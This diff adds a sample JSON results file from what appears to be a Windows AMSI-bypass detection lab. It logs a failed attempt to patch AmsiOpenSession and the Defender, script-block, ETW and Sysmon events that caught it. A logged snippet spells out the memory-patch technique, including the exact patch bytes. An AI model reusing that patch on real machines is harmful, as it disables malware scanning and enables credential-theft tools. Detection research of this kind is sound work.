@@ -1,0 +1,111 @@
+{
+  "metadata": {
+    "timestamp": "2026-11-23T10:13:26.247231",
+    "runLabel": "baseline-OpenSession_run-01",
+    "mode": "baseline",
+    "target": "AmsiOpenSession",
+    "variant": "baseline-OpenSession",
+    "layers": [],
+    "isSampleData": true,
+    "hostname": "AMSI-LAB-VM",
+    "osVersion": "Microsoft Windows NT 10.0.22631.0",
+    "psVersion": "5.1.22621.4111"
+  },
+  "bypassResult": {
+    "executed": true,
+    "success": false,
+    "steps": [
+      {
+        "Step": "LoadLibrary",
+        "Detail": "Loading amsi.dll via LoadLibrary",
+        "Timestamp": "2026-11-23T10:13:26.257231"
+      },
+      {
+        "Step": "GetProcAddress",
+        "Detail": "Resolving AmsiOpenSession via GetProcAddress",
+        "Timestamp": "2026-11-23T10:13:26.267231"
+      },
+      {
+        "Step": "VirtualProtect",
+        "Detail": "Changing memory protection via VirtualProtect",
+        "Timestamp": "2026-11-23T10:13:26.277231"
+      },
+      {
+        "Step": "PatchWrite",
+        "Detail": "Writing static patch bytes: B8 57 00 07 80 C3",
+        "Timestamp": "2026-11-23T10:13:26.287231"
+      },
+      {
+        "Step": "RestoreProtect",
+        "Detail": "Restoring original memory protection",
+        "Timestamp": "2026-11-23T10:13:26.297231"
+      }
+    ],
+    "error": "Windows Defender intercepted bypass attempt",
+    "durationMs": 288
+  },
+  "detections": {
+    "defenderAlerts": [
+      {
+        "eventId": 1116,
+        "timestamp": "2026-11-23T10:13:26.397231",
+        "message": "Windows Defender detected threat: HackTool:PowerShell/AMSIBypass.A targeting AmsiOpenSession",
+        "level": "Warning"
+      },
+      {
+        "eventId": 1117,
+        "timestamp": "2026-11-23T10:13:26.447231",
+        "message": "Windows Defender took action against threat: HackTool:PowerShell/AMSIBypass.A - Action: Quarantine",
+        "level": "Warning"
+      }
+    ],
+    "scriptBlockLogs": [
+      {
+        "eventId": 4104,
+        "timestamp": "2026-11-23T10:13:26.297231",
+        "scriptBlockId": "99e0734c-8f94-47e4-9ce3-03a1e6e0cc55",
+        "contentMatch": true,
+        "contentSnippet": "LoadLibrary(\"amsi.dll\"); GetProcAddress(hAmsi, \"AmsiOpenSession\"); VirtualProtect(pFunc, 6, 0x04, out oldProtect); byte[] patch = new byte[] { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; Marshal.Copy(patch, 0, pFunc, patch.Length);"
+      },
+      {
+        "eventId": 4104,
+        "timestamp": "2026-11-23T10:13:26.302231",
+        "scriptBlockId": "925436f6-be94-4ee3-9557-9345126949b6",
+        "contentMatch": true,
+        "contentSnippet": "Add-Type -TypeDefinition \"... public class BaselineBypass { [DllImport(\"kernel32.dll\")] public static extern IntPtr LoadLibrary ..."
+      }
+    ],
+    "etwEvents": [
+      {
+        "eventId": 4103,
+        "timestamp": "2026-11-23T10:13:26.277231",
+        "message": "CommandInvocation(Add-Type): ParameterBinding(TypeDefinition): BaselineBypass class with DllImport for kernel32.dll LoadLibrary, GetProcAddress, VirtualProtect",
+        "provider": "Microsoft-Windows-PowerShell"
+      }
+    ],
+    "sysmonEvents": [
+      {
+        "eventId": 7,
+        "timestamp": "2026-11-23T10:13:26.347231",
+        "message": "Image loaded: amsi.dll by powershell.exe PID:5126"
+      },
+      {
+        "eventId": 10,
+        "timestamp": "2026-11-23T10:13:26.367231",
+        "message": "Process accessed: powershell.exe accessed amsi.dll memory region with PAGE_READWRITE protection"
+      }
+    ],
+    "summary": {
+      "defenderDetected": true,
+      "scriptBlockDetected": true,
+      "etwDetected": true,
+      "sysmonDetected": true,
+      "totalDetections": 7
+    }
+  },
+  "functionalTest": {
+    "triggerContent": "Invoke-Mimikatz",
+    "amsiBlocked": true,
+    "bypassEffective": false
+  }
+}
